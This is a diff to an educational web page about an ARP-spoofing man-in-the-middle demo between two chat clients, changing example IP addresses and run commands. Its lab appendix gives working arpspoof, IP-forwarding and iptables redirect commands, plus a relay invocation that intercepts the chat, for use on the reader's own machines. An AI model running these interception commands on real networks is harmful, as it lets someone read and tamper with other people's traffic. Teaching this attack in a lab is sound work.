@@ -87,7 +87,7 @@
 </nav>
 <main>
   <header class="hero">
-    <div class="eyebrow">Act 0 &middot; Stage 1 — Barebone</div>
+    <div class="eyebrow">Act 0 &middot; Barebone</div>
     <h1>No Locks, No Names, No Defense</h1>
     <p class="sub">Alice and Bob chat over plain TCP sockets. Trudy doesn't have to break
       anything — there's nothing to break.</p>
@@ -137,8 +137,8 @@
   <section>
     <h2><span class="num">5</span>The Attack, With a Small Example</h2>
     <p>Two forged ARP replies put Trudy in the middle of the link:</p>
-    <pre><code>ARP reply: 192.168.0.123 (Alice) is-at AA:AA:AA:AA:AA:AA   (Trudy's MAC) — sent to Bob
-ARP reply: 192.168.0.152 (Bob)   is-at AA:AA:AA:AA:AA:AA   (Trudy's MAC) — sent to Alice</code></pre>
+    <pre><code>ARP reply: 192.168.136.1 (Alice) is-at AA:AA:AA:AA:AA:AA   (Trudy's MAC) — sent to Bob
+ARP reply: 192.168.136.20 (Bob)   is-at AA:AA:AA:AA:AA:AA   (Trudy's MAC) — sent to Alice</code></pre>
     <p>
       With an <code>iptables</code> redirect steering the now-misdirected TCP connection into a
       listening <code>BareboneTrudy</code> relay, opening Wireshark's <em>Follow TCP Stream</em>
@@ -170,10 +170,10 @@ Bob:   confirmed, thanks</code></pre>
     <h3>How ARP works, and why it's so easy to abuse</h3>
     <p>
       When your computer wants to send data to another machine on the same local network, it
-      knows that machine's <strong>IP address</strong> (a logical address, like 192.168.0.152) but
+      knows that machine's <strong>IP address</strong> (a logical address, like 192.168.136.20) but
       not its <strong>MAC address</strong> (the hardware address burned into the network card,
       which is what actually gets packets delivered on the local wire). ARP (Address Resolution
-      Protocol) bridges the two: the sender broadcasts "who has 192.168.0.152? tell me your MAC,"
+      Protocol) bridges the two: the sender broadcasts "who has 192.168.136.20? tell me your MAC,"
       and the machine with that IP replies "that's me, here's my MAC." The answer gets stored in a
       local <strong>ARP cache</strong> so the question doesn't have to be asked every time.
     </p>
@@ -182,7 +182,7 @@ Bob:   confirmed, thanks</code></pre>
       checked against anything — nothing verifies that the machine answering "that's me" really
       owns that IP. Worse, most systems accept <em>unsolicited</em> ARP replies (ones nobody asked
       for) and will happily overwrite whatever's in their cache with the newest answer they hear.
-      So an attacker can simply broadcast a steady stream of lies: "192.168.0.152 is at
+      So an attacker can simply broadcast a steady stream of lies: "192.168.136.20 is at
       <em>my</em> MAC." Everyone believes it, updates their cache, and starts sending that IP's
       traffic to the attacker. This is <strong>ARP spoofing</strong> (or ARP cache poisoning), and
       it's the foundation of the whole attack in this project.
@@ -230,7 +230,7 @@ Bob:   confirmed, thanks</code></pre>
   <section>
     <h2>Appendix: Running the Real Attack on a LAN (Kali)</h2>
     <p>
-      <code>demo-act0.ps1</code> is a loopback-only rehearsal — Trudy there is just a local relay
+      A single-machine loopback run is only a rehearsal — Trudy there is just a local relay
       Alice dials directly, which proves the chat/relay mechanics work but nothing about ARP
       spoofing. This is the real thing: three separate machines (or VMs) on the same router,
       Trudy poisoning the link between the other two with forged ARP replies and transparently
@@ -238,9 +238,9 @@ Bob:   confirmed, thanks</code></pre>
     </p>
     <p>Example addressing used below — replace with your actual <code>ip -br a</code> /
       <code>ipconfig</code> values:</p>
-    <pre><code>Alice  192.168.0.123   native OS, Wi-Fi
-Bob    192.168.0.152   native OS, Wi-Fi, listening on port 9000
-Trudy  192.168.0.24    Kali (VM or bare metal), bridged interface, e.g. eth0</code></pre>
+    <pre><code>Alice  192.168.136.1   native OS, Wi-Fi
+Bob    192.168.136.20   native OS, Wi-Fi, listening on port 9000
+Trudy  192.168.136.30   Kali VM, host-only interface, e.g. eth0</code></pre>
 
     <h3 style="margin-bottom:4px;">1. Router and host prep</h3>
     <ul>
@@ -248,7 +248,7 @@ Trudy  192.168.0.24    Kali (VM or bare metal), bridged interface, e.g. eth0</co
         and DHCP reservations for all three IPs so nothing shifts mid-demo.</li>
       <li>Kali's network adapter bridged to a real NIC on the TotoLink's LAN (bridging to Wi-Fi
         instead of a wired adapter is the most common reason this doesn't work — check
-        <code>ip -br a</code> for a <code>192.168.0.x</code> address before continuing).</li>
+        <code>ip -br a</code> for a <code>192.168.136.x</code> address before continuing).</li>
       <li>Install the attack tools once: <code>sudo apt update &amp;&amp; sudo apt install -y dsniff wireshark</code></li>
     </ul>
 
@@ -259,26 +259,26 @@ Trudy  192.168.0.24    Kali (VM or bare metal), bridged interface, e.g. eth0</co
     <pre><code>sudo sysctl -w net.ipv4.ip_forward=1
 sudo sysctl -w net.ipv4.conf.all.rp_filter=0</code></pre>
     <p><strong>Terminal 2 — ARP spoof both directions (leave running for the whole demo):</strong></p>
-    <pre><code>sudo arpspoof -i eth0 -t 192.168.0.123 192.168.0.152   # tell Alice: "I'm Bob"
-sudo arpspoof -i eth0 -t 192.168.0.152 192.168.0.123   # tell Bob:   "I'm Alice"</code></pre>
-    <p>(A single-direction <code>arpspoof -i eth0 -t 192.168.0.123 192.168.0.152</code> is enough
+    <pre><code>sudo arpspoof -i eth0 -t 192.168.136.1 192.168.136.20   # tell Alice: "I'm Bob"
+sudo arpspoof -i eth0 -t 192.168.136.20 192.168.136.1   # tell Bob:   "I'm Alice"</code></pre>
+    <p>(A single-direction <code>arpspoof -i eth0 -t 192.168.136.1 192.168.136.20</code> is enough
       to redirect Alice's outbound traffic to Bob through Trudy, which is all this chat demo
       needs — run both directions if you also want Bob's ARP table poisoned for a fuller
       Wireshark picture.)</p>
     <p><strong>Terminal 3 — redirect Alice's chat traffic into Trudy's relay with <code>iptables</code>:</strong></p>
-    <pre><code>sudo iptables -t nat -A PREROUTING -p tcp -d 192.168.0.152 --dport 9000 -j REDIRECT --to-port 6000</code></pre>
+    <pre><code>sudo iptables -t nat -A PREROUTING -p tcp -d 192.168.136.20 --dport 9000 -j REDIRECT --to-port 6000</code></pre>
     <p><strong>Terminal 4 — start the relay, listening on the redirected port:</strong></p>
-    <pre><code>java -cp target/classes com.herrcult69.metm.BareboneTrudy 6000 192.168.0.152 9000</code></pre>
+    <pre><code>java -cp target/classes com.herrcult69.metm.BareboneTrudy 6000 192.168.136.20 9000</code></pre>
     <p>
-      <strong>Now</strong> start Bob (<code>.\run-bob.ps1</code> or
-      <code>java -cp target\classes com.herrcult69.metm.BareboneBob 9000</code>), then Alice
-      (<code>.\run-alice.ps1</code> or
-      <code>java -cp target\classes com.herrcult69.metm.BareboneAlice 192.168.0.152 9000</code>).
+      <strong>Now</strong> start Bob (<code>./bob act0</code> or
+      <code>java -cp target/classes com.herrcult69.metm.BareboneBob 9000</code>), then Alice
+      (<code>.\alice.ps1 act0</code> or
+      <code>java -cp target/classes com.herrcult69.metm.BareboneAlice 192.168.136.20 9000</code>).
       Their first connection attempt is a fresh TCP SYN straight into the already-live redirect —
       no drop, no hang. Trudy's console should show:
     </p>
-    <pre><code>Alice connected from /192.168.0.123:...
-connected onward to Bob at /192.168.0.152:...</code></pre>
+    <pre><code>Alice connected from /192.168.136.1:...
+connected onward to Bob at /192.168.136.20:...</code></pre>
     <p>and the chat looks completely normal from Alice's and Bob's side from there — nothing in
       the application tells them someone is in the middle.</p>
 
